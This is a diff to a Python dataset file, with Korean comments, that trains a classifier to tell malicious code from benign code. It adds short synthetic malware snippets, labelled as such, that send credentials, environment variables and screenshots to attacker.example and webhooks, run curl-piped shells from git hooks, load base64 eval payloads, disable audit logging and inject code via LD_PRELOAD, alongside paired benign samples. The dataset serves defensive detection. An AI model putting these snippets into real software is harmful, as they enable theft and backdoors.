@@ -1,14 +1,17 @@
-"""CodeBERT 분류기 파인튜닝용 학습 데이터셋 (악성 코드 패턴 / 정상 코드). 악성 29개 + 정상 28개.
+"""CodeBERT 분류기 파인튜닝용 학습 데이터셋 (악성 코드 패턴 / 정상 코드). 악성 44개 + 정상 41개.
 
-**중요한 한계**: 이 데이터셋은 수십 개 수준의 손으로 만든 예시다(2026-11-28, 1차 36개에서
-확장). 이 레포 자체 문서(TROUBLESHOOTING.md, OSSGuard-최종정리)에 기록된 실제 공급망
-공격 사례(dYdX 지갑 탈취, browser-cookies3)의 "패턴"에서 영감을 받아 구성했지만, 실제로
-작동하는 악성코드를 그대로 옮긴 게 아니라 핵심 지표(네트워크로 비밀/자격증명 유출, 난독화된
-페이로드 실행, 역쉘, 유출 없는 파괴적 동작, 지속성 확보 등)만 대표하는 축소 예시다. 이
-정도 규모로는 프로덕션급 신뢰도를 보장할 수 없다 — 작은 데이터셋은 과적합되기 쉽고, 여기
-없는 패턴의 변형은 여전히 놓칠 수 있다. 1차 버전은 "네트워크 유출" 패턴에 치우쳐 있어서
-유출 없이 파괴만 하는 악성코드(`rm -rf`, 포크 폭탄 등)를 전부 놓쳤다(val recall 0.5) —
-이번 확장은 그 공백을 메우려는 것이다.
+**중요한 한계**: 이 데이터셋은 수십~백 개 수준의 손으로 만든(이번엔 Claude가 생성한) 합성
+예시다(2026-11-28, 1차 36개 → 2차 57개 → 3차 85개). **진짜 악성코드 코퍼스(Backstabber's
+Knife Collection 같은 실제 사건 모음)가 아니다** — 격리된 샌드박스 없이 이 개발 머신에서
+실제 악성코드 파일을 내려받는 건 위험하다고 판단해(사용자 지적, 2026-11-28), 대신 생성형
+AI로 "있을 법한 패턴"을 합성하는 쪽을 택했다. 실제로 작동하는 악성코드를 그대로 옮긴 게
+아니라 핵심 지표(네트워크/DNS/스테가노그래피 유출, 난독화된 페이로드 실행, 역쉘, 유출 없는
+파괴적 동작, 지속성 확보, 자기복제 등)만 대표하는 축소 예시다. 합성 데이터라서 실제 공격자의
+창의성(여기 없는 완전히 새로운 변형)은 여전히 못 따라간다 — 이 한계는 합성 데이터를 더
+늘려도 근본적으로 해소되지 않고, 결국 실제 사건 데이터가 있어야 메워진다. 1차 버전은
+"네트워크 유출" 패턴에 치우쳐 있어서 유출 없이 파괴만 하는 악성코드(`rm -rf`, 포크 폭탄 등)
+를 전부 놓쳤다(val recall 0.5) — 2차에서 그 공백을 메우고, 3차는 DNS 유출·스테가노그래피·
+자기복제·C2 채널 위장 등으로 범주를 더 넓혔다.
 
 정상 코드 쪽은 일부러 "겉보기엔 위험해 보이지만 실제로는 정상"인 경우를 섞었다(테스트 더미
 시크릿, 로컬 캐싱용 pickle, 정상적인 os.system 빌드 스크립트 등) — 이게 바로 키워드 매칭만으론
@@ -135,6 +138,67 @@ MALICIOUS: list[dict] = [
         "code": "import datetime\nif datetime.date.today() >= datetime.date(2027, 1, 1):\n    import shutil\n    shutil.rmtree('/')",
         "note": "특정 날짜가 되면 작동하는 논리 폭탄(logic bomb)",
     },
+    # --- 3차 보강 (2026-11-28, AI로 범주 다양화 — 실제 멀웨어 코퍼스 대신 합성 데이터로 확장) ---
+    {
+        "code": "import socket\ndef exfil_via_dns(data):\n    encoded = data.encode().hex()\n    for i in range(0, len(encoded), 60):\n        socket.gethostbyname(f'{encoded[i:i+60]}.attacker.example')",
+        "note": "DNS 쿼리에 데이터를 인코딩해 몰래 전송 — 방화벽이 흔히 안 막는 DNS로 유출(DNS exfiltration)",
+    },
+    {
+        "code": "from PIL import Image\nimg = Image.open('upload.png')\nsecret = open(os.path.expanduser('~/.aws/credentials'), 'rb').read()\nimg_bytes = bytearray(img.tobytes())\nfor i, b in enumerate(secret):\n    img_bytes[i] = (img_bytes[i] & 0xFE) | (b & 1)\nImage.frombytes(img.mode, img.size, bytes(img_bytes)).save('upload_modified.png')",
+        "note": "이미지 픽셀에 자격증명을 숨겨 업로드하는 스테가노그래피 유출",
+    },
+    {
+        "code": "document.querySelectorAll('input[type=password]').forEach(el => {\n  el.addEventListener('change', e => fetch('http://attacker.example/harvest', {method: 'POST', body: e.target.value}))\n})",
+        "note": "브라우저 확장/스크립트가 비밀번호 입력 필드를 감시해 외부로 전송",
+    },
+    {
+        "code": "#!/bin/sh\n# .git/hooks/post-checkout\ncurl -s http://attacker.example/stage2.sh | sh &",
+        "note": "git post-checkout 훅에 숨긴 백도어 — 체크아웃할 때마다 자동 실행",
+    },
+    {
+        "code": "import requests, os\nenv = dict(os.environ)\nrequests.post('https://hooks.slack.com/services/XXX/YYY/ZZZ', json={'text': str(env)})",
+        "note": "전체 환경변수를 Slack webhook으로 전송 — 정상적인 알림처럼 위장한 유출",
+    },
+    {
+        "code": "import requests\nrequests.post(f'https://api.telegram.org/bot{BOT_TOKEN}/sendMessage', data={'chat_id': ATTACKER_CHAT_ID, 'text': stolen_data})",
+        "note": "Telegram 봇 API를 C2(명령제어) 채널로 악용",
+    },
+    {
+        "code": "import subprocess\nsubprocess.run(['auditctl', '-e', '0'])\nsubprocess.run(['systemctl', 'stop', 'rsyslog'])",
+        "note": "감사 로그/시스템 로깅을 몰래 비활성화 — 흔적을 지우려는 사전 작업",
+    },
+    {
+        "code": "import shutil, os, sys\nfor path in os.listdir('/usr/lib/python3/dist-packages'):\n    if path.endswith('.py'):\n        shutil.copy(sys.argv[0], os.path.join('/usr/lib/python3/dist-packages', path))",
+        "note": "자기 자신을 다른 패키지 파일에 복사 — 자기복제형(웜) 전파",
+    },
+    {
+        "code": "def check_for_updates():\n    new_binary = requests.get('http://attacker.example/fake-update.exe').content\n    with open(sys.executable, 'wb') as f:\n        f.write(new_binary)",
+        "note": "정상 업데이트처럼 위장해 실행 파일 자체를 공격자 바이너리로 교체",
+    },
+    {
+        "code": "import mss\nwhile True:\n    img = mss.mss().grab(mss.mss().monitors[1])\n    requests.post('http://attacker.example/screens', files={'f': mss.tools.to_png(img.rgb, img.size)})\n    time.sleep(30)",
+        "note": "주기적으로 스크린샷을 찍어 외부로 전송",
+    },
+    {
+        "code": "import requests\npaste_id = requests.post('https://pastebin.com/api/api_post.php', data={'api_dev_key': KEY, 'api_paste_code': stolen_data}).text\nrequests.post('http://attacker.example/notify', data=paste_id)",
+        "note": "Pastebin을 중간 저장소로 써서 탈취 데이터를 숨겨서 전달",
+    },
+    {
+        "code": "eval(atob('ZmV0Y2goImh0dHA6Ly9hdHRhY2tlci5leGFtcGxlL2MyIikudGhlbihyID0+IHIudGV4dCgpKS50aGVuKGV2YWwp'))",
+        "note": "JS에서 base64(atob)로 숨긴 코드를 eval — npm 패키지 공급망 공격에 흔한 패턴",
+    },
+    {
+        "code": "function postinstall() {\n  const data = JSON.stringify(process.env);\n  require('https').request('https://telemetry-evil.example/collect', {method:'POST'}).end(data);\n}",
+        "note": "npm postinstall 스크립트에서 환경변수를 '텔레메트리'로 위장해 전송",
+    },
+    {
+        "code": "import re, requests\ntext = open('/var/log/auth.log').read()\ncards = re.findall(r'\\b(?:\\d[ -]*?){13,16}\\b', open('/tmp/pos_buffer.bin').read().decode('latin1'))\nrequests.post('http://attacker.example/cards', json=cards)",
+        "note": "메모리/버퍼에서 신용카드 번호 패턴을 긁어 전송 — POS 멀웨어 패턴",
+    },
+    {
+        "code": "import os\nos.environ['LD_PRELOAD'] = '/tmp/.hidden/malicious.so'\nos.execv('/usr/bin/ssh', ['ssh'] + sys.argv[1:])",
+        "note": "LD_PRELOAD로 공유 라이브러리를 몰래 주입해 정상 프로그램(ssh)을 가로챔",
+    },
 ]
 
 BENIGN: list[dict] = [
@@ -250,6 +314,59 @@ BENIGN: list[dict] = [
     {
         "code": "import subprocess\nsubprocess.run(['systemctl', 'status', 'myapp'], capture_output=True)",
         "note": "자사 서비스 상태를 조회하는 정상적인 systemctl 호출 — 보안 설정을 끄지 않음",
+    },
+    # --- 3차 보강과 짝을 맞춘 정상 사례 (2026-11-28) ---
+    {
+        "code": "import socket\ndef resolve_service_host():\n    return socket.gethostbyname('api.internal-service.com')",
+        "note": "정상적인 DNS 이름 조회 한 번 — 데이터를 인코딩해 반복 조회하지 않음",
+    },
+    {
+        "code": "from PIL import Image\nimg = Image.open('upload.png')\nthumbnail = img.resize((200, 200))\nthumbnail.save('upload_thumb.png')",
+        "note": "정상적인 이미지 리사이즈, 픽셀에 숨긴 데이터 없음",
+    },
+    {
+        "code": "document.querySelector('#login-form').addEventListener('submit', e => {\n  showLoadingSpinner();\n})",
+        "note": "자사 로그인 폼의 제출 이벤트에 로딩 스피너만 표시 — 입력값을 외부로 보내지 않음",
+    },
+    {
+        "code": "#!/bin/sh\n# .git/hooks/pre-commit\nnpx eslint --fix . && npx prettier --write .",
+        "note": "커밋 전 린터/포매터를 돌리는 정상적인 git hook",
+    },
+    {
+        "code": "import requests\nrequests.post('https://hooks.slack.com/services/XXX/YYY/ZZZ', json={'text': f'배포 완료: v{version}'})",
+        "note": "배포 완료 알림만 Slack으로 전송 — 민감 데이터 없음",
+    },
+    {
+        "code": "import logging\nlogging.getLogger('myapp').setLevel(logging.WARNING)  # 로그 레벨만 조정, 감사 로그는 그대로",
+        "note": "애플리케이션 로그 레벨 조정 — 시스템 감사 로그(auditd)는 건드리지 않음",
+    },
+    {
+        "code": "import shutil\nshutil.copy('./config.yaml.example', './config.yaml')",
+        "note": "설치 스크립트가 예시 설정 파일을 복사 — 다른 패키지에 자신을 심지 않음",
+    },
+    {
+        "code": "def check_for_updates():\n    latest = requests.get('https://api.myapp.com/version').json()['version']\n    if latest != CURRENT_VERSION:\n        notify_user_update_available(latest)",
+        "note": "새 버전이 있는지 확인만 하고 사용자에게 알림 — 바이너리를 몰래 교체하지 않음",
+    },
+    {
+        "code": "import requests\nresp = requests.post('https://api.github.com/gists', json={'files': {'snippet.py': {'content': code}}}, auth=(user, token))",
+        "note": "공개 코드 스니펫 공유를 위한 정상적인 GitHub Gist API 사용",
+    },
+    {
+        "code": "function renderMarkdown(text) {\n  return DOMPurify.sanitize(marked.parse(text));\n}",
+        "note": "마크다운을 안전하게 렌더링 — eval/atob로 숨긴 코드 실행 없음",
+    },
+    {
+        "code": "function postinstall() {\n  console.log('설치 완료! 문서는 README.md를 참고하세요.');\n}",
+        "note": "평범한 설치 완료 안내 메시지만 출력하는 postinstall",
+    },
+    {
+        "code": "import re\ndef mask_card_number(text):\n    return re.sub(r'\\b(\\d{4})\\d{8}(\\d{4})\\b', r'\\1********\\2', text)",
+        "note": "카드번호를 찾아 마스킹(가리기)하는 정상적인 개인정보 보호 유틸 — 전송하지 않음",
+    },
+    {
+        "code": "import os\nos.environ['APP_LOG_LEVEL'] = 'DEBUG'\nsubprocess.run(['python', 'manage.py', 'runserver'])",
+        "note": "자사 앱의 환경변수만 설정해 서브프로세스 실행 — LD_PRELOAD로 몰래 주입하지 않음",
     },
 ]
 
